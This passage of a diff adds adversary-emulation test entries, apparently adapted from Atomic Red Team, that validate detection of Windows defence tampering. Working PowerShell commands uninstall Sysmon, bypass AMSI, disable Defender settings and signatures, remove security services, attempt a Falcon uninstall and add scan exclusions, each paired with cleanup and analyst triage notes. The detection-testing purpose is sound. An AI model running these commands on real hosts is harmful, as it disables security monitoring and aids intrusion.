+          SysmonDrv)) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Sysmon is installed and its SysmonDrv filter driver is loaded
+    execute:
+      shell: powershell
+      command: |
+        $svc = Get-Service Sysmon64, Sysmon -ErrorAction SilentlyContinue | Select-Object -First 1
+        $exe = (Get-CimInstance Win32_Service -Filter "Name='$($svc.Name)'").PathName.Trim('"')
+        $bak = "$env:TEMP\simtest-sysmon"
+        New-Item -ItemType Directory -Force -Path $bak | Out-Null
+        Copy-Item $exe "$bak\$(Split-Path $exe -Leaf)" -Force
+        reg export "HKLM\SYSTEM\CurrentControlSet\Services\SysmonDrv\Parameters" "$bak\params.reg" /y | Out-Null
+        reg query "HKLM\SYSTEM\CurrentControlSet\Services\SysmonDrv\Parameters" /v Rules 2>$null | Set-Content "$bak\rules.txt"
+        if (-not (Test-Path "$bak\params.reg")) { Write-Error "could not save the Sysmon configuration, so Sysmon was not uninstalled"; exit 1 }
+        & $exe -u
+        Start-Sleep -Seconds 3
+        if (Get-Service Sysmon64, Sysmon -ErrorAction SilentlyContinue) { Write-Error "Sysmon is still installed"; exit 1 }
+      timeout_seconds: 600
+    success_criteria: The Sysmon service is removed.
+    cleanup:
+      shell: powershell
+      command: |
+        $bak = "$env:TEMP\simtest-sysmon"
+        if (Get-Service Sysmon64, Sysmon -ErrorAction SilentlyContinue) { exit 0 }
+        $exe = Get-ChildItem $bak -Filter "Sysmon*.exe" | Select-Object -First 1
+        if (-not $exe) { exit 1 }
+        & $exe.FullName -accepteula -i | Out-Null
+        reg import "$bak\params.reg" 2>$null
+        Restart-Service Sysmon64, Sysmon -ErrorAction SilentlyContinue
+      verify: |
+        $bak = "$env:TEMP\simtest-sysmon"
+        if (-not (Test-Path $bak)) { exit 0 }
+        if (-not (Get-Service Sysmon64, Sysmon -ErrorAction SilentlyContinue)) { exit 1 }
+        $now = reg query "HKLM\SYSTEM\CurrentControlSet\Services\SysmonDrv\Parameters" /v Rules 2>$null
+        if ((Test-Path "$bak\rules.txt") -and (Compare-Object (Get-Content "$bak\rules.txt") $now)) { exit 1 }
+        Remove-Item $bak -Recurse -Force
+        exit 0
+    analyst_notes:
+      triage: Sysmon event 4 (state changed) or the last Sysmon events from the host; service deletion (System 7045
+        absent, Security 4697 on reinstall); sysmon -u command line.
+      false_positives: Sysmon upgrades.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 90c16011-d97a-40d8-911c-bd5e7319c440
+    name: AMSI turned off in the current PowerShell process (amsiInitFailed)
+    description: Sets PowerShell's private amsiInitFailed field with reflection, so AMSI stops scanning scripts in
+      that PowerShell process. This well-known string is itself blocked by AMSI on current Defender, which records
+      as a failure with Defender's message.
+    source:
+      type: art
+      art_guid: 695eed40-e949-40e5-b306-b4031e4154bd
+      art_name: AMSI Bypass - AMSI InitFailed
+      changes: 'Success reads the field back in the same process; ART''s cleanup sets the field in a new PowerShell
+        process, which has no effect, so nothing is cleaned up: the change ends with the process.'
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+        if (-not [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').GetValue($null)) { Write-Error "the field was not set"; exit 1 }
+    success_criteria: amsiInitFailed is true in the test's PowerShell process.
+    cleanup:
+      shell: powershell
+      command: 'Write-Output "Nothing to undo: the change only lived in the test''s PowerShell process."'
+    analyst_notes:
+      triage: AMSI detections of the amsiInitFailed string (Defender alert AmsiTamper); PowerShell 4104 script block
+        logs.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: eae28e0b-6fb8-4a8d-9b0b-e52ec03a0bf4
+    name: Defender's AMSI provider registration deleted
+    description: Deletes the registry key that registers Microsoft Defender as an AMSI provider, so new processes
+      no longer send script content to Defender for scanning.
+    source:
+      type: art
+      art_guid: 13f09b91-c953-438e-845b-b585e51cac9b
+      art_name: AMSI Bypass - Remove AMSI Provider Reg Key
+      changes: The key is exported first and imported back afterwards (ART recreates an empty key, which leaves AMSI
+        broken because the provider's settings are gone); success checks the key is gone; cleanup checks it is back
+        with its values.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "HKLM:\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFE}") { exit
+          0 } else { exit 1 }
+        shell: powershell
+        description: Defender's AMSI provider key exists
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFE}"
+        reg export $k "$env:TEMP\simtest-amsi-provider.reg" /y | Out-Null
+        if (-not (Test-Path "$env:TEMP\simtest-amsi-provider.reg")) { Write-Error "could not export the provider key, so it was not deleted"; exit 1 }
+        Remove-Item -Path "HKLM:\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFE}" -Recurse
+        if (Test-Path "HKLM:\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFE}") { Write-Error "the key is still there"; exit 1 }
+    success_criteria: The AMSI provider key is deleted.
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-amsi-provider.reg") { reg import "$env:TEMP\simtest-amsi-provider.reg"
+        2>$null }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-amsi-provider.reg")) { exit 0 }
+        if (-not (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFE}" -ErrorAction SilentlyContinue)) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-amsi-provider.reg" -Force
+        exit 0
+    analyst_notes:
+      triage: Registry key deletion under SOFTWARE\Microsoft\AMSI\Providers (Sysmon 12); Defender tamper alerts.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: fde5d3cb-61e7-4a20-b846-f90c00d281da
+    name: Security service stopped and disabled
+    description: Stops a security product's Windows service and sets it to disabled, with net stop and sc config.
+      The default is McAfee DLP's agent service; set --arg service_name=<service> for your product.
+    source:
+      type: art
+      art_guid: a1230893-56ac-4c81-b644-2108e982f8f5
+      art_name: Disable Arbitrary Security Windows Service
+      changes: The service's start type and running state are recorded and put back exactly (ART always sets automatic);
+        skipped where the service does not exist; success checks it stopped and is disabled.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      service_name:
+        description: Service to stop and disable.
+        type: string
+        default: McAfeeDLPAgentService
+    dependencies:
+      - check: if (Get-Service -Name "#{service_name}" -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: 'The #{service_name} service exists'
+    execute:
+      shell: powershell
+      command: |
+        $svc = Get-CimInstance Win32_Service -Filter "Name='#{service_name}'"
+        if (-not $svc) { Write-Error "service not found"; exit 1 }
+        @{ StartMode = $svc.StartMode; State = $svc.State } | ConvertTo-Json | Set-Content "$env:TEMP\simtest-svc-#{service_name}.json"
+        net.exe stop "#{service_name}"
+        sc.exe config "#{service_name}" start= disabled | Out-Null
+        $s = Get-CimInstance Win32_Service -Filter "Name='#{service_name}'"
+        if ($s.State -ne "Stopped" -or $s.StartMode -ne "Disabled") { Write-Error "the service was not stopped and disabled (protected?)"; exit 1 }
+    success_criteria: The service is stopped and its start type is Disabled.
+    cleanup:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-svc-#{service_name}.json"
+        if (Test-Path $f) {
+            $was = Get-Content -Raw $f | ConvertFrom-Json
+            sc.exe config "#{service_name}" start= $(@{ Auto = "auto"; Manual = "demand"; Disabled = "disabled"; Boot = "boot"; System = "system" }[$was.StartMode]) | Out-Null
+            if ($was.State -eq "Running") { Start-Service -Name "#{service_name}" -ErrorAction SilentlyContinue }
+        }
+      verify: |
+        $f = "$env:TEMP\simtest-svc-#{service_name}.json"
+        if (-not (Test-Path $f)) { exit 0 }
+        $was = Get-Content -Raw $f | ConvertFrom-Json
+        $svc = Get-CimInstance Win32_Service -Filter "Name='#{service_name}'"
+        if ($svc.StartMode -ne $was.StartMode) { exit 1 }
+        if ($was.State -eq "Running" -and $svc.State -ne "Running") { exit 1 }
+        Remove-Item $f -Force
+        exit 0
+    analyst_notes:
+      triage: Service control events (System 7036, 7040) for security products; net stop or sc config against them.
+      false_positives: Product upgrades.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 240e2c67-ba93-49be-bcf5-f6d72de5b4e0
+    name: Defender protections turned off with Set-MpPreference
+    description: Turns off Defender's real-time monitoring, behaviour monitoring, script scanning and block-at-first-sight
+      with Set-MpPreference. With Tamper Protection on, Defender ignores these changes, which the test reports as
+      a failure.
+    source:
+      type: art
+      art_guid: 6b8df440-51ec-4d53-bf83-899591c9b5d7
+      art_name: Tamper with Windows Defender ATP PowerShell
+      changes: The four settings are recorded and put back exactly (ART always turns them on); success reads them
+        back, so a change blocked by Tamper Protection is not reported as success; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        $p = Get-MpPreference
+        $was = [ordered]@{}
+        $was["DisableRealtimeMonitoring"] = [bool]$p.DisableRealtimeMonitoring
+        $was["DisableBehaviorMonitoring"] = [bool]$p.DisableBehaviorMonitoring
+        $was["DisableScriptScanning"] = [bool]$p.DisableScriptScanning
+        $was["DisableBlockAtFirstSeen"] = [bool]$p.DisableBlockAtFirstSeen
+        $was | ConvertTo-Json | Set-Content "$env:TEMP\simtest-mppref.json"
+        Set-MpPreference -DisableRealtimeMonitoring 1
+        Set-MpPreference -DisableBehaviorMonitoring 1
+        Set-MpPreference -DisableScriptScanning 1
+        Set-MpPreference -DisableBlockAtFirstSeen 1
+        $p = Get-MpPreference
+        $off = @("DisableRealtimeMonitoring", "DisableBehaviorMonitoring", "DisableScriptScanning", "DisableBlockAtFirstSeen") | Where-Object { -not $p.$_ }
+        if ($off) { Write-Error "not changed (Tamper Protection or policy blocked it): $($off -join ', ')"; exit 1 }
+    success_criteria: All four settings read as turned off.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-mppref.json") {
+            $was = Get-Content -Raw "$env:TEMP\simtest-mppref.json" | ConvertFrom-Json
+            Set-MpPreference -DisableRealtimeMonitoring $was.DisableRealtimeMonitoring
+            Set-MpPreference -DisableBehaviorMonitoring $was.DisableBehaviorMonitoring
+            Set-MpPreference -DisableScriptScanning $was.DisableScriptScanning
+            Set-MpPreference -DisableBlockAtFirstSeen $was.DisableBlockAtFirstSeen
+        }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-mppref.json")) { exit 0 }
+        $was = Get-Content -Raw "$env:TEMP\simtest-mppref.json" | ConvertFrom-Json
+        $p = Get-MpPreference
+        if ([bool]$p.DisableRealtimeMonitoring -ne $was.DisableRealtimeMonitoring) { exit 1 }
+        if ([bool]$p.DisableBehaviorMonitoring -ne $was.DisableBehaviorMonitoring) { exit 1 }
+        if ([bool]$p.DisableScriptScanning -ne $was.DisableScriptScanning) { exit 1 }
+        if ([bool]$p.DisableBlockAtFirstSeen -ne $was.DisableBlockAtFirstSeen) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-mppref.json" -Force
+        exit 0
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts.
+      false_positives: Administrators or management tools changing Defender settings; Group Policy or Intune changes
+        appear as 5007 too.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 58aadabe-13b2-492d-8897-4526794ba5f5
+    name: Defender service stop and disable attempted with sc
+    description: Tries to stop the WinDefend service and set it to disabled with sc. Defender's service is protected,
+      so on a healthy host this is refused; a refusal is reported as a failure with sc's message, which shows protection
+      works.
+    source:
+      type: art
+      art_guid: aa875ed4-8935-47e2-b2c5-6ec00ab220d2
+      art_name: Tamper with Windows Defender Command Prompt
+      changes: The start type is recorded and put back exactly; ART's cleanup uses start=enabled, which sc does not
+        accept, so it never restored anything; success checks the service really stopped. Runs sc.exe from PowerShell
+        so the start type can be recorded and the result checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        $svc = Get-CimInstance Win32_Service -Filter "Name='WinDefend'"
+        if (-not $svc) { Write-Error "service not found"; exit 1 }
+        @{ StartMode = $svc.StartMode; State = $svc.State } | ConvertTo-Json | Set-Content "$env:TEMP\simtest-svc-WinDefend.json"
+        sc.exe stop WinDefend
+        sc.exe config WinDefend start= disabled
+        sc.exe query WinDefend
+        if ((Get-Service WinDefend).Status -ne "Stopped") { Write-Error "WinDefend is still running: the change was refused"; exit 1 }
+    success_criteria: WinDefend is stopped.
+    cleanup:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-svc-WinDefend.json"
+        if (Test-Path $f) {
+            $was = Get-Content -Raw $f | ConvertFrom-Json
+            sc.exe config "WinDefend" start= $(@{ Auto = "auto"; Manual = "demand"; Disabled = "disabled"; Boot = "boot"; System = "system" }[$was.StartMode]) | Out-Null
+            if ($was.State -eq "Running") { Start-Service -Name "WinDefend" -ErrorAction SilentlyContinue }
+        }
+      verify: |
+        $f = "$env:TEMP\simtest-svc-WinDefend.json"
+        if (-not (Test-Path $f)) { exit 0 }
+        $was = Get-Content -Raw $f | ConvertFrom-Json
+        $svc = Get-CimInstance Win32_Service -Filter "Name='WinDefend'"
+        if ($svc.StartMode -ne $was.StartMode) { exit 1 }
+        if ($was.State -eq "Running" -and $svc.State -ne "Running") { exit 1 }
+        Remove-Item $f -Force
+        exit 0
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. sc.exe stop/config WinDefend command lines.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 7eede830-89de-478b-817a-181e168976a6
+    name: Defender turned off by policy (DisableAntiSpyware)
+    description: Sets the DisableAntiSpyware policy value. Current Defender versions ignore it when Tamper Protection
+      is on.
+    source:
+      type: art
+      art_guid: 1b3e0146-a1e5-4c5c-89fb-1bb2ffe8fc45
+      art_name: Tamper with Windows Defender Registry
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the policy key is created if missing (ART's Set-ItemProperty fails without
+        it); success reads the value back.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender
+        value: DisableAntiSpyware
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
+        if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }
+        Set-ItemProperty $k -Name DisableAntiSpyware -Value 1
+        if ((Get-ItemProperty $k).DisableAntiSpyware -ne 1) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: DisableAntiSpyware is 1.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Registry writes under Policies\Microsoft\Windows
+        Defender (Sysmon 13).
+      false_positives: Administrators or management tools changing Defender settings; Group Policy or Intune changes
+        appear as 5007 too.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: b7e48b53-a2e9-46e6-be0e-7ab6852fbdab
+    name: Excel macro warnings and Protected View turned off
+    description: Turns off Excel's macro warnings (VBAWarnings = 1, enable all macros) and Protected View for internet
+      files, unsafe locations and attachments, in the user's registry.
+    source:
+      type: art
+      art_guid: 6f5fb61b-4e56-4a3d-a8c3-82e13686c6d7
+      art_name: Disable Microsoft Office Security Features
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); New-Item calls that failed when the keys already existed are replaced
+        with -Force; success reads the values back.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCU\Software\Microsoft\Office\16.0\Excel\Security
+        value: VBAWarnings
+      - key: HKCU\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView
+        value: DisableInternetFilesInPV
+      - key: HKCU\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView
+        value: DisableUnsafeLocationsInPV
+      - key: HKCU\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView
+        value: DisableAttachementsInPV
+    execute:
+      shell: powershell
+      command: |
+        $sec = "HKCU:\Software\Microsoft\Office\16.0\Excel\Security"
+        New-Item -Path "$sec\ProtectedView" -Force | Out-Null
+        New-ItemProperty -Path $sec -Name "VBAWarnings" -Value 1 -PropertyType DWord -Force | Out-Null
+        foreach ($n in "DisableInternetFilesInPV", "DisableUnsafeLocationsInPV", "DisableAttachementsInPV") { New-ItemProperty -Path "$sec\ProtectedView" -Name $n -Value 1 -PropertyType DWord -Force | Out-Null }
+        if ((Get-ItemProperty $sec).VBAWarnings -ne 1 -or (Get-ItemProperty "$sec\ProtectedView").DisableInternetFilesInPV -ne 1) { Write-Error "the values were not written"; exit 1 }
+    success_criteria: VBAWarnings is 1 and the three Protected View values are 1.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes to Office\*\Security and ProtectedView by anything other than Office or Group Policy.
+      false_positives: Users changing Trust Center settings.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 30f1b146-c14b-455b-87da-88b8477aa06e
+    name: Defender signatures removed with MpCmdRun -RemoveDefinitions
+    description: Removes all of Defender's installed signature updates with MpCmdRun -RemoveDefinitions -All, leaving
+      it with only the base signatures. Cleanup downloads current signatures again, which needs internet access or
+      a configured update source.
+    source:
+      type: art
+      art_guid: 3d47daaa-2f56-43e0-94cc-caf5d8d52a68
+      art_name: Remove Windows Defender Definition Files
+      changes: The signature version is recorded first; cleanup runs a signature update (ART has no cleanup, leaving
+        Defender without current signatures) and checks the version is back to at least what it was.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        (Get-MpComputerStatus).AntivirusSignatureVersion | Set-Content "$env:TEMP\simtest-sigver.txt"
+        & "$env:ProgramFiles\Windows Defender\MpCmdRun.exe" -RemoveDefinitions -All
+        if ($LASTEXITCODE -ne 0) { Write-Error "MpCmdRun refused (Tamper Protection?)"; exit 1 }
+      timeout_seconds: 900
+    success_criteria: MpCmdRun removes the definitions and exits 0.
+    cleanup:
+      shell: powershell
+      command: '& "$env:ProgramFiles\Windows Defender\MpCmdRun.exe" -SignatureUpdate | Out-Null'
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-sigver.txt")) { exit 0 }
+        $was = [version](Get-Content "$env:TEMP\simtest-sigver.txt").Trim()
+        if ([version](Get-MpComputerStatus).AntivirusSignatureVersion -lt $was) { Write-Error "signatures are older than before the test: run a Defender update"; exit 1 }
+        Remove-Item "$env:TEMP\simtest-sigver.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. MpCmdRun.exe -RemoveDefinitions command lines;
+        event 2006/2010 for signature changes.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: d5847711-4287-4d5c-bb0e-187631f8164d
+    name: Security service stopped and deleted
+    description: Stops a security product's service and deletes it with Remove-Service. Cleanup recreates the service
+      from its recorded settings, but a product's recovery options and permissions are not restored, so reinstall
+      the product if it misbehaves. Set --arg service_name=<service> for your product.
+    source:
+      type: art
+      art_guid: ae753dda-0f15-4af6-a168-b9ba16143143
+      art_name: Stop and Remove Arbitrary Security Windows Service
+      changes: The service's path, start type, display name and account are recorded and the service is recreated
+        in cleanup (ART has none); uses sc.exe delete where Remove-Service (PowerShell 6+) is missing; skipped where
+        the service does not exist; success checks it is gone.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: true
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      service_name:
+        description: Service to stop and delete.
+        type: string
+        default: McAfeeDLPAgentService
+    dependencies:
+      - check: if (Get-Service -Name "#{service_name}" -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: 'The #{service_name} service exists'
+    execute:
+      shell: powershell
+      command: |
+        $s = Get-CimInstance Win32_Service -Filter "Name='#{service_name}'"
+        $s | Select-Object Name, DisplayName, PathName, StartMode, StartName | ConvertTo-Json | Set-Content "$env:TEMP\simtest-svcdel.json"
+        Stop-Service -Name "#{service_name}" -Force -ErrorAction SilentlyContinue
+        if (Get-Command Remove-Service -ErrorAction SilentlyContinue) { Remove-Service -Name "#{service_name}" } else { sc.exe delete "#{service_name}" | Out-Null }
+        Start-Sleep -Seconds 2
+        if (Get-Service -Name "#{service_name}" -ErrorAction SilentlyContinue) { Write-Error "the service still exists (protected?)"; exit 1 }
+    success_criteria: The service no longer exists.
+    cleanup:
+      shell: powershell
+      command: |
+        if (-not (Test-Path "$env:TEMP\simtest-svcdel.json")) { exit 0 }
+        if (Get-Service -Name "#{service_name}" -ErrorAction SilentlyContinue) { exit 0 }
+        $w = Get-Content -Raw "$env:TEMP\simtest-svcdel.json" | ConvertFrom-Json
+        $mode = @{ Auto = "auto"; Manual = "demand"; Disabled = "disabled"; Boot = "boot"; System = "system" }[$w.StartMode]
+        sc.exe create "#{service_name}" binPath= "$($w.PathName)" start= $mode DisplayName= "$($w.DisplayName)" obj= "$($w.StartName)" | Out-Null
+        if ($mode -eq "auto") { Start-Service -Name "#{service_name}" -ErrorAction SilentlyContinue }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-svcdel.json")) { exit 0 }
+        if (-not (Get-Service -Name "#{service_name}" -ErrorAction SilentlyContinue)) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-svcdel.json" -Force
+        exit 0
+    analyst_notes:
+      triage: Service deletion (sc delete / Remove-Service command lines; registry key removal under Services); the
+        product going silent in its console.
+      false_positives: Product uninstalls.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: f4516f07-3123-4f99-950f-eb675537706f
+    name: CrowdStrike Falcon uninstall attempted on Windows
+    description: Runs the Falcon sensor installer from the package cache with /uninstall. With uninstall protection
+      on (the default), Falcon refuses without a maintenance token, which is the expected result and shows protection
+      works. If it succeeds, the sensor must be reinstalled with your CID.
+    source:
+      type: art
+      art_guid: b32b1ccf-f7c1-49bc-9ddd-7d7466a7b297
+      art_name: Uninstall Crowdstrike Falcon on Windows
+      changes: Only runs the installer whose signature is CrowdStrike's; success checks the CSFalconService service
+        is gone; cleanup cannot reinstall the sensor (that needs your installer and CID), so its check fails and tells
+        you to reinstall if the uninstall went through.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: true
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      falcond_path:
+        description: Path to the Falcon installer, if known.
+        type: path
+        default: C:\ProgramData\Package Cache\{7489ba93-b668-447f-8401-7e57a6fe538d}\WindowsSensor.exe
+    dependencies:
+      - check: if (Get-Service CSFalconService -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The CrowdStrike Falcon sensor is installed
+    execute:
+      shell: powershell
+      command: |
+        $inst = $null
+        if (Test-Path "#{falcond_path}") { $inst = "#{falcond_path}" } else {
+            $inst = Get-ChildItem -Path "C:\ProgramData\Package Cache" -Include "WindowsSensor*.exe" -Recurse -ErrorAction SilentlyContinue | Where-Object { $sig = Get-AuthenticodeSignature $_.FullName; $sig.Status -eq "Valid" -and $sig.SignerCertificate.Subject -like "*CrowdStrike*" } | Select-Object -First 1 -ExpandProperty FullName }
+        if (-not $inst) { Write-Error "no signed Falcon installer found in the package cache"; exit 1 }
+        Start-Process -FilePath $inst -ArgumentList "/repair", "/uninstall", "/quiet" -Wait
+        Start-Sleep -Seconds 10
+        if (Get-Service CSFalconService -ErrorAction SilentlyContinue) { Write-Error "Falcon is still installed (uninstall protection refused it)"; exit 1 }
+      timeout_seconds: 900
+    success_criteria: The Falcon service is removed.
+    cleanup:
+      shell: powershell
+      command: Write-Output "If the sensor was removed, reinstall it with your installer and CID (WindowsSensor.exe
+        /install /quiet CID=<your CID>)."
+      verify: 'if (Get-Service CSFalconService -ErrorAction SilentlyContinue) { exit 0 } else { Write-Error "Falcon
+        is not installed: reinstall it with your CID"; exit 1 }'
+    analyst_notes:
+      triage: Falcon's own uninstall and tamper alerts; MsiInstaller events 1034/11724; the host going offline in
+        the Falcon console.
+      false_positives: Planned sensor removals.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 3821a607-0679-46e9-ba73-5b333348ca19
+    name: Defender folder exclusion added
+    description: Adds a folder to Defender's exclusions with Add-MpPreference, so files there are not scanned.
+    source:
+      type: art
+      art_guid: 0b19f4ee-de90-4059-88cb-63c800c683ed
+      art_name: Tamper with Windows Defender Evade Scanning -Folder
+      changes: Fails instead of changing nothing if the exclusion already exists, so cleanup can never remove a real
+        exclusion; success reads the exclusion list back (Tamper Protection blocks this on many hosts); cleanup is
+        verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      excluded_folder:
+        description: Folder to exclude.
+        type: path
+        default: C:\Temp
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        $before = @((Get-MpPreference).ExclusionPath)
+        if ($before -contains "#{excluded_folder}") { Write-Error "#{excluded_folder} is already excluded, so the test would change nothing"; exit 1 }
+        Add-MpPreference -ExclusionPath "#{excluded_folder}"
+        if (-not (@((Get-MpPreference).ExclusionPath) -contains "#{excluded_folder}")) { Write-Error "the exclusion was not added (Tamper Protection or policy blocked it)"; exit 1 }
+    success_criteria: The folder appears in Defender's exclusion list.
+    cleanup:
+      shell: powershell
+      command: Remove-MpPreference -ExclusionPath "#{excluded_folder}" -ErrorAction SilentlyContinue
+      verify: if (@((Get-MpPreference).ExclusionPath) -contains "#{excluded_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
